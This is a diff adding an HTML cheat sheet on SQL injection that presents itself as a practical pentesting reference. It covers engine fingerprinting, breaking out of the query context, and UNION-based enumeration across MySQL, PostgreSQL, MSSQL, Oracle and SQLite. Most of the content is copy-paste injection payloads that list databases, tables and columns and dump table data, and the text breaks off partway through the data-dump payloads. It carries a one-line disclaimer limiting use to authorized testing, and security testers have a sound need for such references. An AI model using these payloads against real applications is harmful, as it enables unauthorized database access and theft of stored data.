@@ -1,0 +1,619 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SQL Injection — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#2bd4a0; --accent-d:#1f8f5f; --amber:#e0a54a; --blue:#6cb6ff;
+  --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#0f8f5f; --accent-d:#0f8f5f; --amber:#b5771a; --blue:#1769c0;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+.chips{display:flex;flex-wrap:wrap;gap:5px;margin:0 2px 12px}
+.chip{background:var(--code);border:1px solid var(--border);color:var(--muted);border-radius:20px;
+  padding:3px 10px;font-size:11.5px;cursor:pointer;user-select:none}
+.chip:hover{color:var(--text)}
+.chip.on{background:#10251d;color:var(--accent);border-color:var(--accent-d)}
+body.light .chip.on{background:#e3f3ec}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:#10251d;color:var(--accent);border-left-color:var(--accent)}
+body.light #nav a.active{background:#e3f3ec}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.ln{display:block}
+.c-cmt{color:var(--muted)}
+.lbl-con{color:var(--accent);font-weight:700}
+.lbl-sin{color:var(--amber);font-weight:700}
+.lbl-alt{color:var(--blue);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+/* filtro por motor */
+body[class*="eng-"] .ln[data-eng]{display:none}
+body.eng-mysql .ln[data-eng="mysql"],
+body.eng-postgres .ln[data-eng="postgres"],
+body.eng-mssql .ln[data-eng="mssql"],
+body.eng-oracle .ln[data-eng="oracle"],
+body.eng-sqlite .ln[data-eng="sqlite"]{display:block}
+body[class*="eng-"] .ln.blank{display:none}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#06281d;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">SQL<span>i</span></div>
+  <span class="tag">Injection reference · multi-engine</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <div class="chips">
+    <span class="chip on" data-eng="">All</span>
+    <span class="chip" data-eng="mysql">MySQL</span>
+    <span class="chip" data-eng="postgres">Postgres</span>
+    <span class="chip" data-eng="mssql">MSSQL</span>
+    <span class="chip" data-eng="oracle">Oracle</span>
+    <span class="chip" data-eng="sqlite">SQLite</span>
+  </div>
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>SQL Injection — Reference</h1>
+    <div class="sub">Manual exploitation + scripts · multi-engine</div>
+    <div class="meta">Aleix Pascual · 2026-11-21</div>
+  </div>
+  <div id="content">
+<p>A practical reference for finding and exploiting <strong>SQL injection</strong> across the common engines
+(MySQL/MariaDB, PostgreSQL, MSSQL, Oracle, SQLite): engine fingerprinting, UNION-based,
+error-based and blind techniques, with copy-paste payloads and helper scripts. Use only on
+systems you are authorized to test.</p>
+<h1 id="workflow">Workflow</h1>
+<p>The order is the same across engines, only the syntax changes:</p>
+<ol>
+<li><strong>Detect</strong> the injection and the <strong>context</strong> (string vs numeric, how to break out, how to comment).</li>
+<li><strong>Identify the engine</strong> (fingerprint).</li>
+<li>Pick the technique based on what the app returns:<ul>
+<li>Reflects <strong>rows/data</strong> → <strong>UNION-based</strong> (fastest).</li>
+<li>Reflects the <strong>error text</strong> → <strong>error-based</strong>.</li>
+<li>Only changes <strong>true/false</strong> or <strong>timing</strong> → <strong>blind</strong>.</li>
+</ul>
+</li>
+<li><strong>Enumerate</strong>: version → current database → databases/schemas → tables → columns → dump.</li>
+<li>Document payloads and results.</li>
+</ol>
+<h1 id="identify-the-engine">Identify the engine</h1>
+<p>Whichever one doesn't error / returns something is your engine:</p>
+<table>
+<thead>
+<tr>
+<th>Test</th>
+<th>MySQL/MariaDB</th>
+<th>PostgreSQL</th>
+<th>MSSQL</th>
+<th>Oracle</th>
+<th>SQLite</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Concatenate</td>
+<td><code>concat('a','b')</code></td>
+<td><code>'a'\|\|'b'</code></td>
+<td><code>'a'+'b'</code></td>
+<td><code>'a'\|\|'b'</code></td>
+<td><code>'a'\|\|'b'</code></td>
+</tr>
+<tr>
+<td>Version</td>
+<td><code>@@version</code></td>
+<td><code>version()</code></td>
+<td><code>@@version</code></td>
+<td><code>banner FROM v$version</code></td>
+<td><code>sqlite_version()</code></td>
+</tr>
+<tr>
+<td>Comment</td>
+<td><code>-- -</code>, <code>#</code></td>
+<td><code>-- -</code></td>
+<td><code>-- -</code></td>
+<td><code>-- -</code></td>
+<td><code>-- -</code></td>
+</tr>
+<tr>
+<td>SELECT without table</td>
+<td>no <code>FROM</code></td>
+<td>no <code>FROM</code></td>
+<td>no <code>FROM</code></td>
+<td><strong>needs <code>FROM dual</code></strong></td>
+<td>no <code>FROM</code></td>
+</tr>
+<tr>
+<td>Sleep</td>
+<td><code>SLEEP(5)</code></td>
+<td><code>pg_sleep(5)</code></td>
+<td><code>WAITFOR DELAY</code></td>
+<td><code>DBMS_PIPE.RECEIVE_MESSAGE</code></td>
+<td>(no sleep)</td>
+</tr>
+</tbody>
+</table>
+<p>Keyword fingerprint (an expression that is only valid/true on one engine):</p>
+<pre><code><span class="ln" data-eng="mysql">MySQL:       connection_id()=connection_id()   |  crc32('a')=crc32('a')</span><span class="ln" data-eng="mssql">MSSQL:       @@CONNECTIONS&gt;0                    |  USER_ID(1)=USER_ID(1)</span><span class="ln" data-eng="oracle">Oracle:      ROWNUM=ROWNUM                      |  LNNVL(0=123)</span><span class="ln" data-eng="postgres">PostgreSQL:  5::int=5                           |  current_database()=current_database()</span><span class="ln" data-eng="sqlite">SQLite:      sqlite_version()=sqlite_version()  |  last_insert_rowid()&gt;1</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>Error fingerprint (a lone single quote):</p>
+<pre><code><span class="ln" data-eng="mysql">MySQL       '   -&gt; &quot;You have an error in your SQL syntax&quot;</span><span class="ln" data-eng="postgres">PostgreSQL  '   -&gt; &quot;unterminated quoted string&quot;   | 1' -&gt; &quot;syntax error at or near&quot;</span><span class="ln" data-eng="mssql">MSSQL       '   -&gt; &quot;Unclosed quotation mark&quot;      | 1' -&gt; &quot;conversion of the varchar value&quot;</span><span class="ln" data-eng="oracle">Oracle      '   -&gt; ORA-00933 / ORA-01756          | 1' -&gt; ORA-00923</span><span class="ln" data-eng="sqlite">SQLite      '   -&gt; &quot;unrecognized token&quot; / &quot;near&quot;</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="quick-recipe">Quick recipe</h2>
+<ol>
+<li><strong>Lone quote</strong> <code>'</code> and read the error → match it against the signatures above.</li>
+<li><strong>Concatenation</strong> (string context): <code>'+'a</code> concatenates on MSSQL; <code>'||'a</code> on Oracle/Postgres/SQLite;
+   on MySQL <code>||</code> is logical OR by default, so you need <code>concat('a','b')</code>.</li>
+<li><strong>Version</strong> of the candidate: <code>@@version</code> (MySQL/MSSQL), <code>version()</code> (Postgres),
+   <code>banner FROM v$version</code> (Oracle), <code>sqlite_version()</code> (SQLite).</li>
+<li><strong>Confirm</strong> with an expression that only works on that engine (the keyword table),
+   e.g. <code>' AND sqlite_version()=sqlite_version()-- -</code>.</li>
+</ol>
+<h1 id="techniques-per-engine">Techniques per engine</h1>
+<p>Which channel to use on each engine. <strong>Boolean-based</strong> works on all of them (with <code>substr</code> +
+comparison), so it's not listed.</p>
+<table>
+<thead>
+<tr>
+<th>Engine</th>
+<th>UNION-based</th>
+<th>Error-based</th>
+<th>Time-based</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>MySQL/MariaDB</td>
+<td><code>UNION SELECT</code> + <code>group_concat</code></td>
+<td><code>extractvalue</code> / <code>updatexml</code></td>
+<td><code>SLEEP(5)</code> · <code>IF(cond,SLEEP(5),0)</code></td>
+</tr>
+<tr>
+<td>PostgreSQL</td>
+<td><code>UNION SELECT</code> + <code>string_agg</code></td>
+<td><code>CAST(.. AS int)</code></td>
+<td><code>pg_sleep(5)</code></td>
+</tr>
+<tr>
+<td>MSSQL</td>
+<td><code>UNION SELECT</code> + <code>STRING_AGG</code></td>
+<td><code>CONVERT(int,..)</code></td>
+<td><code>WAITFOR DELAY '0:0:5'</code></td>
+</tr>
+<tr>
+<td>Oracle</td>
+<td><code>UNION SELECT .. FROM dual</code> + <code>LISTAGG</code></td>
+<td><code>XMLType</code> · <code>CTXSYS.DRITHSX.SN</code></td>
+<td><code>DBMS_PIPE.RECEIVE_MESSAGE('a',5)</code></td>
+</tr>
+<tr>
+<td>SQLite</td>
+<td><code>UNION SELECT</code> + <code>group_concat</code></td>
+<td><code>json_extract</code> (invalid path)</td>
+<td><code>randomblob</code> (approx., no sleep)</td>
+</tr>
+</tbody>
+</table>
+<p>The concrete payloads for each cell are in their sections (UNION-based, Error-based, Blind).</p>
+<h1 id="injection-context">Injection context</h1>
+<p>The payload changes with how your input lands in the query.</p>
+<p><strong>Break out of the string.</strong> If it's <code>WHERE col = '&lt;input&gt;'</code>, close with <code>'</code>. If numeric
+<code>WHERE id = &lt;input&gt;</code>, no quote. Try:</p>
+<pre><code><span class="ln">'           -&gt; error or different response  =&gt; string context</span><span class="ln">' -- -      -&gt; valid query with no filter</span><span class="ln">1 AND 1=1   -&gt; same as 1  =&gt; numeric context</span><span class="ln">1 AND 1=2   -&gt; different  =&gt; confirms numeric</span><span class="ln blank">&nbsp;</span></code></pre>
+<p><strong>Comment the rest.</strong> <code>-- -</code> (space required after <code>--</code>), or <code>#</code> on MySQL.</p>
+<blockquote>
+<p><strong>AND vs OR (key for error-based).</strong> If your condition uses <code>AND</code> and the left side is already
+false (<code>col='' AND ...</code>), many engines won't evaluate the right side (short-circuit) and your
+error function never fires. Use <strong><code>OR</code></strong> to force evaluation, or inject on a value that does
+return a row. In UNION-based this doesn't matter.</p>
+</blockquote>
+<h1 id="union-based">UNION-based</h1>
+<p>You add your own <code>SELECT</code> with the same number of columns and read your data in the response.</p>
+<blockquote>
+<p><strong>Placeholders.</strong> <code>&lt;table&gt;</code> and <code>&lt;col1&gt;</code>, <code>&lt;col2&gt;</code>… in the payloads are placeholders: replace
+them with the real names the <strong>tables</strong> and <strong>columns</strong> steps give you (in the commands,
+likewise with <code>YOUR_TABLE</code> and <code>col1,col2</code>). Anything not marked (<code>information_schema</code>,
+<code>sqlite_master</code>, <code>all_users</code>, <code>pragma_table_info</code>, <code>v$version</code>…) is a system object and goes
+as-is.</p>
+</blockquote>
+<h2 id="number-of-columns">Number of columns</h2>
+<pre><code><span class="ln">' ORDER BY 1-- -</span><span class="ln">' ORDER BY 2-- -       (go up until it errors; the good one is the previous)</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>Or with <code>NULL</code> (type-agnostic):</p>
+<pre><code><span class="ln">' UNION SELECT NULL-- -</span><span class="ln">' UNION SELECT NULL,NULL-- -        (Oracle: ... FROM dual)</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="visible-column">Visible column</h2>
+<pre><code><span class="ln">' UNION SELECT 'a','b','c'-- -        (find which one shows: a, b or c)</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>The column you see (e.g. 2) is where you'll put the data. It must accept text; on Postgres/Oracle
+leave <code>NULL</code> in the others.</p>
+<h2 id="output-separator-with-and-without">Output separator (with and without)</h2>
+<p>The <code>SEPARATOR</code> (MySQL/MariaDB) or the 2nd argument (others) only decides how values are joined;
+it <strong>doesn't affect whether the injection works</strong>. Rule of thumb:</p>
+<ul>
+<li><strong>In the browser (UNION reflected in HTML):</strong> prefer <strong>without</strong> separator (comma) or a
+  <strong>visible</strong> one. A <code>0x0a</code> (newline) collapses in HTML and everything looks glued together.</li>
+<li><strong>For the script:</strong> use <code>0x0a</code> / <code>char(10)</code>; it reads the raw text and newlines stay tidy.</li>
+</ul>
+<pre><code><span class="ln">(none)       -&gt; comma by default    =&gt; a,b,c           (visible in browser)</span><span class="ln">0x7c         -&gt; |                    =&gt; a|b|c           (visible in browser)</span><span class="ln">0x3c62723e   -&gt; &lt;br&gt;                 =&gt; a&lt;br&gt;b&lt;br&gt;c     (real line break in browser)</span><span class="ln">0x0a         -&gt; newline              =&gt; collapses in HTML, ideal for the script</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>Separator syntax per engine (<code>0x0a</code> equals <code>char(10)</code>):</p>
+<pre><code><span class="ln" data-eng="mysql">MySQL/MariaDB : group_concat(col SEPARATOR 0x0a)          | none -&gt; comma by default</span><span class="ln" data-eng="postgres">PostgreSQL    : string_agg(col, chr(10))                  | or ',' / '|'  (2nd arg mandatory)</span><span class="ln" data-eng="mssql">MSSQL         : STRING_AGG(col, char(10))                 | or ',' / '|'  (2nd arg mandatory)</span><span class="ln" data-eng="oracle">Oracle        : LISTAGG(col, chr(10)) WITHIN GROUP (...)  | or ',' / '|'  (2nd arg mandatory)</span><span class="ln" data-eng="sqlite">SQLite        : group_concat(col, char(10))               | no 2nd arg -&gt; comma</span><span class="ln blank">&nbsp;</span></code></pre>
+<blockquote>
+<p>Below, each task gives the payload in both variants: <code>with</code> separator (<code>0x0a</code>/<code>char(10)</code>, for
+the script) and <code>without</code> separator (comma, to read by hand in the browser). On
+Postgres/MSSQL/Oracle the 2nd arg is mandatory, so "without" = pass <code>','</code>.</p>
+</blockquote>
+<h2 id="version-current-database-and-user">Version, current database and user</h2>
+<p>Single values (one datum): <strong>no separator here</strong>, so no with/without variant.
+Example with 3 columns, visible = 2:</p>
+<pre><code><span class="ln" data-eng="mysql">MySQL/MariaDB:</span><span class="ln" data-eng="mysql">' UNION SELECT NULL,@@version,NULL-- -</span><span class="ln" data-eng="mysql">' UNION SELECT NULL,concat(database(),0x3a,current_user()),NULL-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="postgres">PostgreSQL:</span><span class="ln" data-eng="postgres">' UNION SELECT NULL,version(),NULL-- -</span><span class="ln" data-eng="postgres">' UNION SELECT NULL,current_database()||':'||current_user,NULL-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="mssql">MSSQL:</span><span class="ln" data-eng="mssql">' UNION SELECT NULL,@@version,NULL-- -</span><span class="ln" data-eng="mssql">' UNION SELECT NULL,DB_NAME()+':'+SYSTEM_USER,NULL-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="oracle">Oracle:</span><span class="ln" data-eng="oracle">' UNION SELECT NULL,banner,NULL FROM v$version WHERE rownum=1-- -</span><span class="ln" data-eng="oracle">' UNION SELECT NULL,(SELECT user FROM dual),NULL FROM dual-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="sqlite">SQLite:</span><span class="ln" data-eng="sqlite">' UNION SELECT NULL,sqlite_version(),NULL-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="databases-and-schemas">Databases and schemas</h2>
+<p><code>information_schema.schemata</code> lists all databases/schemas on MySQL, PostgreSQL and MSSQL. Oracle
+uses <code>all_users</code> (schemas are users) and SQLite <code>pragma_database_list</code>.</p>
+<pre><code><span class="ln" data-eng="mysql"><span class="c-cmt"># MySQL/MariaDB  (schema_name = each database)</span></span><span class="ln" data-eng="mysql"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,group_concat(schema_name SEPARATOR 0x0a),NULL FROM information_schema.schemata-- -</span><span class="ln" data-eng="mysql"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,group_concat(schema_name),NULL FROM information_schema.schemata-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="postgres"><span class="c-cmt"># PostgreSQL  (schemata = schemas; pg_database = real databases)</span></span><span class="ln" data-eng="postgres"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,string_agg(schema_name,chr(10)),NULL FROM information_schema.schemata-- -</span><span class="ln" data-eng="postgres"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,string_agg(schema_name,','),NULL FROM information_schema.schemata-- -</span><span class="ln" data-eng="postgres"><span class="lbl-alt">dbs:</span>     ' UNION SELECT NULL,string_agg(datname,','),NULL FROM pg_database-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="mssql"><span class="c-cmt"># MSSQL  (sys.databases = databases; schemata = schemas)</span></span><span class="ln" data-eng="mssql"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,STRING_AGG(name,char(10)),NULL FROM sys.databases-- -</span><span class="ln" data-eng="mssql"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,STRING_AGG(name,','),NULL FROM sys.databases-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="oracle"><span class="c-cmt"># Oracle  (schemas are users)</span></span><span class="ln" data-eng="oracle"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,LISTAGG(username,chr(10)) WITHIN GROUP (ORDER BY username),NULL FROM all_users-- -</span><span class="ln" data-eng="oracle"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,LISTAGG(username,',') WITHIN GROUP (ORDER BY username),NULL FROM all_users-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="sqlite"><span class="c-cmt"># SQLite  (attached databases only)</span></span><span class="ln" data-eng="sqlite"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,group_concat(name,char(10)),NULL FROM pragma_database_list-- -</span><span class="ln" data-eng="sqlite"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,group_concat(name),NULL FROM pragma_database_list-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<p>With another database's name (e.g. <code>corp</code>), jump to its tables without changing connection:</p>
+<pre><code><span class="ln" data-eng="mysql">MySQL:   ' UNION SELECT NULL,group_concat(table_name),NULL FROM information_schema.tables WHERE table_schema='corp'-- -</span><span class="ln" data-eng="mssql">MSSQL:   ' UNION SELECT NULL,STRING_AGG(table_name,','),NULL FROM corp.information_schema.tables-- -</span><span class="ln" data-eng="oracle">Oracle:  ' UNION SELECT NULL,LISTAGG(table_name,',') WITHIN GROUP (ORDER BY table_name),NULL FROM all_tables WHERE owner='CORP'-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<blockquote>
+<p>PostgreSQL can't cross <strong>databases</strong> on the same connection; it can reach other <strong>schemas</strong> with
+<code>WHERE table_schema='otherschema'</code>. On Oracle the owner (<code>owner</code>) goes in UPPERCASE.</p>
+</blockquote>
+<h2 id="tables">Tables</h2>
+<pre><code><span class="ln" data-eng="mysql"><span class="c-cmt"># MySQL/MariaDB</span></span><span class="ln" data-eng="mysql"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,group_concat(table_name SEPARATOR 0x0a),NULL FROM information_schema.tables WHERE table_schema=database()-- -</span><span class="ln" data-eng="mysql"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,group_concat(table_name),NULL FROM information_schema.tables WHERE table_schema=database()-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="postgres"><span class="c-cmt"># PostgreSQL</span></span><span class="ln" data-eng="postgres"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,string_agg(table_name,chr(10)),NULL FROM information_schema.tables WHERE table_schema='public'-- -</span><span class="ln" data-eng="postgres"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,string_agg(table_name,','),NULL FROM information_schema.tables WHERE table_schema='public'-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="mssql"><span class="c-cmt"># MSSQL (2017+)</span></span><span class="ln" data-eng="mssql"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,STRING_AGG(table_name,char(10)),NULL FROM information_schema.tables-- -</span><span class="ln" data-eng="mssql"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,STRING_AGG(table_name,','),NULL FROM information_schema.tables-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="oracle"><span class="c-cmt"># Oracle</span></span><span class="ln" data-eng="oracle"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,LISTAGG(table_name,chr(10)) WITHIN GROUP (ORDER BY table_name),NULL FROM user_tables-- -</span><span class="ln" data-eng="oracle"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,LISTAGG(table_name,',') WITHIN GROUP (ORDER BY table_name),NULL FROM user_tables-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="sqlite"><span class="c-cmt"># SQLite</span></span><span class="ln" data-eng="sqlite"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,group_concat(name,char(10)),NULL FROM sqlite_master WHERE type='table'-- -</span><span class="ln" data-eng="sqlite"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,group_concat(name),NULL FROM sqlite_master WHERE type='table'-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="columns">Columns</h2>
+<pre><code><span class="ln" data-eng="mysql"><span class="c-cmt"># MySQL/MariaDB</span></span><span class="ln" data-eng="mysql"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,group_concat(column_name SEPARATOR 0x0a),NULL FROM information_schema.columns WHERE table_name='&lt;table&gt;'-- -</span><span class="ln" data-eng="mysql"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,group_concat(column_name),NULL FROM information_schema.columns WHERE table_name='&lt;table&gt;'-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="postgres"><span class="c-cmt"># PostgreSQL</span></span><span class="ln" data-eng="postgres"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,string_agg(column_name,chr(10)),NULL FROM information_schema.columns WHERE table_name='&lt;table&gt;'-- -</span><span class="ln" data-eng="postgres"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,string_agg(column_name,','),NULL FROM information_schema.columns WHERE table_name='&lt;table&gt;'-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="mssql"><span class="c-cmt"># MSSQL</span></span><span class="ln" data-eng="mssql"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,STRING_AGG(column_name,char(10)),NULL FROM information_schema.columns WHERE table_name='&lt;table&gt;'-- -</span><span class="ln" data-eng="mssql"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,STRING_AGG(column_name,','),NULL FROM information_schema.columns WHERE table_name='&lt;table&gt;'-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="oracle"><span class="c-cmt"># Oracle (table in UPPERCASE)</span></span><span class="ln" data-eng="oracle"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,LISTAGG(column_name,chr(10)) WITHIN GROUP (ORDER BY column_name),NULL FROM all_tab_columns WHERE table_name='&lt;TABLE&gt;'-- -</span><span class="ln" data-eng="oracle"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,LISTAGG(column_name,',') WITHIN GROUP (ORDER BY column_name),NULL FROM all_tab_columns WHERE table_name='&lt;TABLE&gt;'-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="sqlite"><span class="c-cmt"># SQLite</span></span><span class="ln" data-eng="sqlite"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,group_concat(name,char(10)),NULL FROM pragma_table_info('&lt;table&gt;')-- -</span><span class="ln" data-eng="sqlite"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,group_concat(name),NULL FROM pragma_table_info('&lt;table&gt;')-- -</span><span class="ln blank">&nbsp;</span></code></pre>
+<h2 id="data-dump">Data dump</h2>
+<pre><code><span class="ln" data-eng="mysql"><span class="c-cmt"># MySQL/MariaDB</span></span><span class="ln" data-eng="mysql"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,group_concat(&lt;col1&gt;,0x3a,&lt;col2&gt;,0x3a,&lt;col3&gt; SEPARATOR 0x0a),NULL FROM &lt;table&gt;-- -</span><span class="ln" data-eng="mysql"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,group_concat(&lt;col1&gt;,0x3a,&lt;col2&gt;,0x3a,&lt;col3&gt;),NULL FROM &lt;table&gt;-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="postgres"><span class="c-cmt"># PostgreSQL</span></span><span class="ln" data-eng="postgres"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,string_agg(&lt;col1&gt;||':'||&lt;col2&gt;||':'||&lt;col3&gt;,chr(10)),NULL FROM &lt;table&gt;-- -</span><span class="ln" data-eng="postgres"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,string_agg(&lt;col1&gt;||':'||&lt;col2&gt;||':'||&lt;col3&gt;,','),NULL FROM &lt;table&gt;-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="mssql"><span class="c-cmt"># MSSQL</span></span><span class="ln" data-eng="mssql"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,STRING_AGG(CONCAT(&lt;col1&gt;,':',&lt;col2&gt;,':',&lt;col3&gt;),char(10)),NULL FROM &lt;table&gt;-- -</span><span class="ln" data-eng="mssql"><span class="lbl-sin">without:</span> ' UNION SELECT NULL,STRING_AGG(CONCAT(&lt;col1&gt;,':',&lt;col2&gt;,':',&lt;col3&gt;),','),NULL FROM &lt;table&gt;-- -</span><span class="ln blank">&nbsp;</span><span class="ln" data-eng="oracle"><span class="c-cmt"># Oracle</span></span><span class="ln" data-eng="oracle"><span class="lbl-con">with:</span>    ' UNION SELECT NULL,LISTAGG(&lt;col1&gt;||':'||&lt;col2&gt;||':'||&lt;col3&gt;,chr(10)) 